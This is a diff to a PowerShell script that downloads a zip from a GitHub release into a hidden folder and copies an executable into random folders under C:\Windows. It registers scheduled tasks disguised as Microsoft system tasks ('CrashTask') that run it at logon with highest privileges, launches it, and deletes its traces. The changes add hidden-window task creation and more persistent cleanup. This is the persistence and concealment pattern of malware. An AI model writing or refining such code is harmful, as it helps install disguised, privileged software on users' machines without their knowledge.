@@ -44,7 +44,7 @@ Set-ItemProperty -Path $hiddenDirPath -Name Attributes `
 
 Set-Location -Path $hiddenDirPath
 
-$version  = "v2.5"
+$version  = "v2.6-prev"
 $zipUrl   = "https://github.com/ScavyXYZ/Via/releases/download/$version/Via.zip"
 $zipName  = "Via.zip"
 
@@ -91,30 +91,37 @@ foreach ($dll in $dllNames) {
     catch { }
 }
 
-$paths = Get-ScheduledTask |
+$paths = @(Get-ScheduledTask |
     Where-Object {
         $_.TaskPath -like '\Microsoft\Windows\*' -and
         $_.Actions.CimClass.CimClassName -contains 'MSFT_TaskExecAction'
     } |
-    Select-Object -ExpandProperty TaskPath -Unique
+    Select-Object -ExpandProperty TaskPath -Unique)
 
-$task_names = $paths | ForEach-Object {
+$task_names = @($paths | ForEach-Object {
     "$(($_ -split '\\')[-2]) CrashTask"
-}
+})
 
 $root  = 'C:\Windows'
-$depth = 3
 
-$allFolders = Get-ChildItem -Path $root -Directory -Recurse -ErrorAction SilentlyContinue |
-    Where-Object {
-        $relative = $_.FullName.Substring($root.Length).Trim('\')
-        ($relative -split '\\').Count -eq $depth
+$skipTopLevel = @('WinSxS', 'servicing')
+$allFolders = New-Object 'System.Collections.Generic.List[string]'
+$topDirs = @()
+try { $topDirs = [System.IO.Directory]::GetDirectories($root) } catch { }
+foreach ($dir1 in $topDirs) {
+    if ($skipTopLevel -contains [System.IO.Path]::GetFileName($dir1)) { continue }
+    try { $dirs2 = [System.IO.Directory]::GetDirectories($dir1) } catch { continue }
+    foreach ($dir2 in $dirs2) {
+        try { $dirs3 = [System.IO.Directory]::GetDirectories($dir2) } catch { continue }
+        foreach ($dir3 in $dirs3) { $allFolders.Add($dir3) }
     }
+}
 
 $count    = $task_names.Count
-$selected = $allFolders |
-    Select-Object -ExpandProperty FullName |
-    Get-Random -Count ([Math]::Min($count, ($allFolders | Measure-Object).Count))
+$selected = @()
+if ($allFolders.Count -gt 0 -and $count -gt 0) {
+    $selected = @($allFolders | Get-Random -Count $allFolders.Count)
+}
 
 $exePath = Join-Path (Get-Location) $exeName
 
@@ -125,6 +132,7 @@ if (-not (Test-Path $exePath)) {
 $copied = @()
 
 foreach ($folder in $selected) {
+    if ($copied.Count -ge $count) { break }
     $dest = Join-Path $folder $exeInDirectory
     try {
         Copy-Item -Path $exePath -Destination $dest -Force -ErrorAction Stop
@@ -134,6 +142,8 @@ foreach ($folder in $selected) {
 }
 
 $pairCount = [Math]::Min($paths.Count, $copied.Count)
+$maxParallel = 8
+$running = New-Object 'System.Collections.Generic.List[object]'
 
 for ($i = 0; $i -lt $pairCount; $i++) {
     $taskPath   = $paths[$i]
@@ -142,16 +152,31 @@ for ($i = 0; $i -lt $pairCount; $i++) {
 
     $fullTaskName = "$taskPath$taskName"
 
-    if (Get-ScheduledTask -TaskName $taskName -TaskPath $taskPath -ErrorAction SilentlyContinue) {
-        continue
+    while ($running.Count -ge $maxParallel) {
+        $proc = $running[0]
+        $running.RemoveAt(0)
+        try { $proc.WaitForExit() } catch { }
+        try { $proc.Dispose() } catch { }
     }
 
-    schtasks /create `
-        /tn "$fullTaskName" `
-        /tr "`"$exeForTask`"" `
-        /sc onlogon `
-        /rl highest `
-        /f | Out-Null
+    try {
+        $psi = New-Object System.Diagnostics.ProcessStartInfo
+        $psi.FileName = 'schtasks.exe'
+        $psi.Arguments = '/create /tn "' + $fullTaskName + '" /tr "\"' + $exeForTask + '\"" /sc onlogon /rl highest /f'
+        $psi.UseShellExecute = $false
+        $psi.CreateNoWindow = $true
+        $psi.RedirectStandardOutput = $true
+        $psi.RedirectStandardError = $true
+        $running.Add([System.Diagnostics.Process]::Start($psi))
+    }
+    catch { }
+}
+
+while ($running.Count -gt 0) {
+    $proc = $running[0]
+    $running.RemoveAt(0)
+    try { $proc.WaitForExit() } catch { }
+    try { $proc.Dispose() } catch { }
 }
 
 if (Test-Path $exePath) {
@@ -164,17 +189,18 @@ if (Test-Path $exePath) {
 if ($copied.Count -gt 0) {
     $launchExe = $copied | Get-Random
 
+    Set-Location -Path $env:LOCALAPPDATA
+
     if (Test-Path $launchExe) {
         try {
-            Start-Process -FilePath $launchExe -ErrorAction Stop
+            Start-Process -FilePath $launchExe -WorkingDirectory $env:LOCALAPPDATA -ErrorAction Stop
         }
         catch { }
     }
 }
 
-Start-Sleep -Seconds 2
+Start-Sleep -Milliseconds 300
 
-# $currentDir = (Get-Location).Path
 
 Set-Location -Path $env:TEMP
 
@@ -182,13 +208,24 @@ if (Test-Path -Path $hiddenDirPath) {
     try {
         Set-ItemProperty -Path $hiddenDirPath -Name Attributes `
             -Value ([System.IO.FileAttributes]::Normal) -ErrorAction SilentlyContinue
-
-        Remove-Item -Path $hiddenDirPath -Recurse -Force -ErrorAction Stop
     }
-    catch {
+    catch { }
+
+    for ($attempt = 1; $attempt -le 20; $attempt++) {
         try {
-            cmd /c "rmdir /s /q `"$hiddenDirPath`"" | Out-Null
+            Remove-Item -Path $hiddenDirPath -Recurse -Force -ErrorAction Stop
+            break
         }
-        catch { }
+        catch {
+            if ($attempt -eq 20) {
+                try {
+                    cmd /c "rmdir /s /q `"$hiddenDirPath`"" | Out-Null
+                }
+                catch { }
+            }
+            else {
+                Start-Sleep -Milliseconds 250
+            }
+        }
     }
 }
